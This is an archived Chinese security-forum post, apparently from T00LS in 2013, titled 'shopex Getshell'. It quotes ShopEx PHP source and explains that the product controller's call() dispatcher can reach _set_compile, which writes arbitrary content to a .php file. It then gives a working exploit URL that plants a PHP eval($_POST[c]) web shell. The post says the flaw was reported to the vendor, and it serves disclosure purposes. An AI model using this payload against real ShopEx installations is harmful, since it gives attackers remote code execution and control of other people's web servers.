@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【我爱T00LS】shopex Getshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【我爱T00LS】shopex Getshell</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2013-09-04 16:30:45
+
+<br>
+
+浏览：7131
+
+&nbsp;&nbsp;
+
+评论：55
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【我爱T00LS】shopex Getshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-04 16:30:45</span>
+<span class="meta_comments"><a href="articles-24129.html#comments">55</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">7131</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div id="code0"><pre><code class="php">ctl.product.php<br>
+<br>
+class ctl_product extends shopPage{<br>
+<br>
+&nbsp; &nbsp; var $_call = 'call';<br>
+&nbsp; &nbsp; var $type = 'goods';<br>
+&nbsp; &nbsp; var $seoTag = array('shopname','brand','goods_name','goods_cat','goods_intro','goods_brief','brand_kw','goods_kw','goods_price','update_time','goods_bn');<br>
+&nbsp; &nbsp; function ctl_product(){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;parent::shopPage();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;title&nbsp; &nbsp; = $this-&gt;system-&gt;getConf('site.goods_title');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;keywords = $this-&gt;system-&gt;getConf('site.goods_meta_key_words');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;desc&nbsp; &nbsp;&nbsp;&nbsp;= $this-&gt;system-&gt;getConf('site.goods_meta_desc');<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; function call(){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$args = func_get_args();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$action = array_shift($args);<br>
+//echo $args."||".var_dump($this);<br>
+//echo 1111;<br>
+var_dump($args);<br>
+var_dump(get_class_methods($this));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(method_exists($this,$action)){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return call_user_func_array(array(&amp;$this,$action),$args);//可以执行一些 系统自带的函数 我们找下有没可利用的<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+pageFactory.php<br>
+ public function _set_compile( $key, &amp;$content )//就调用这个函数 可以直接写出shell<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ( !$this-&gt;force_compile )<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;file_put_contents( $this-&gt;compile_dir.$key.".php", $content );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }</code></pre></div>test<div id="code1"><pre><code class="php">[url]http://xx.com/product-12-[/url]&lt;script%20language="php"&gt;eval($_POST[c])%3B-_set_compile.html</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309041630c90e53fcdbcee135.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309041630c90e53fcdbcee135.png" class="size-full visible animated" width="480px"></a></div><br>
+已经提交官方了 估计已经修复了</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
